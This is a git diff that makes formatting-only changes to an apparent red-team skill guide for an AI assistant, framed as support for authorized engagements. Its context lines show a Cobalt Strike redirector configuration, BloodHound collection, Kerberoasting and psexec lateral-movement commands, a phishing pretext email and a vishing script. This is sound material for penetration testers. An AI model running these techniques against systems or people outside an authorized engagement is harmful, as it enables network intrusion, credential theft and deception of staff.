@@ -149,6 +149,7 @@ If critical systems are impacted unexpectedly:
 ```
 
 **Engagement Planning Script:**
+
 ```bash
 python scripts/engagement_planner.py --scope scope.json --output plan.md
 ```
@@ -173,6 +174,7 @@ python scripts/engagement_planner.py --scope scope.json --output plan.md
 4. **Domain Selection** — Aged domains, categorized (business/tech), valid cert
 
 **Redirector Setup (Apache mod_rewrite):**
+
 ```apache
 # Redirect only Cobalt Strike beacon traffic to team server
 # Everything else → sends to legitimate domain (blend in)
@@ -191,6 +193,7 @@ RewriteRule ^(.*)$ https://microsoft.com/ [R=302,L]  # Decoy redirect
 - Set sleep/jitter to blend with normal traffic intervals
 
 **OPSEC Checklist:**
+
 ```
 Infrastructure OPSEC:
 [ ] Team server not directly accessible from internet
@@ -215,6 +218,7 @@ Operational OPSEC:
 **When the user asks about AD attack paths for authorized engagements:**
 
 **BloodHound Analysis Workflow:**
+
 ```bash
 # Collection (run on domain-joined host in scope)
 # PowerShell-based (noisier but complete)
@@ -235,7 +239,7 @@ SharpHound.exe -c All --outputdirectory C:\temp\
 **Key AD Attack Techniques (authorized):**
 
 | Technique | ATT&CK ID | Tool | Description |
-| -----------|-----------|------|-------------|
+| ----------- | ----------- | ------ | ------------- |
 | Kerberoasting | T1558.003 | Rubeus, Impacket | Request TGS for SPNs → crack offline |
 | AS-REP Roasting | T1558.004 | Rubeus, GetNPUsers.py | Users with no pre-auth required |
 | Pass-the-Hash | T1550.002 | Impacket, CrackMapExec | Use NTLM hash without cracking |
@@ -246,6 +250,7 @@ SharpHound.exe -c All --outputdirectory C:\temp\
 | Silver Ticket | T1558.002 | Mimikatz | Forge TGS for specific service |
 
 **Kerberoasting (authorized use):**
+
 ```bash
 # Using Impacket (Linux → Windows domain)
 GetUserSPNs.py -dc-ip 192.168.1.10 domain.local/user:password -request
@@ -258,6 +263,7 @@ hashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt
 ```
 
 **Lateral Movement Options:**
+
 ```bash
 # PsExec style (via Impacket)
 psexec.py domain.local/admin:password@192.168.1.20
@@ -290,6 +296,7 @@ rdesktop -u admin -p password 192.168.1.20
 6. **Reporting metrics** — Click rate, credential submission rate, report rate
 
 **Pretext Template (for authorized campaigns):**
+
 ```
 Subject: Action Required: IT Security Policy Update — Password Reset Required
 
@@ -315,6 +322,7 @@ IT Security Team
 ```
 
 **Vishing Script Template:**
+
 ```
 Caller: "Hi, this is [Name] from IT Security. We've detected some unusual 
 activity on your account. I need to verify your identity. Can I get your
@@ -402,7 +410,7 @@ python scripts/engagement_planner.py --scope scope.json --output plan.md
 ## Skill Integration
 
 | Condition | Adjacent Skill |
-| -----------|---------------|
+| ----------- | --------------- |
 | Initial recon phase | → Skill 01 (Recon & OSINT) |
 | Exploit confirmed vulnerabilities | ← Skill 03 (Exploit Development) |
 | Provide findings for defensive improvements | → Skill 15 (Blue Team Defense) |
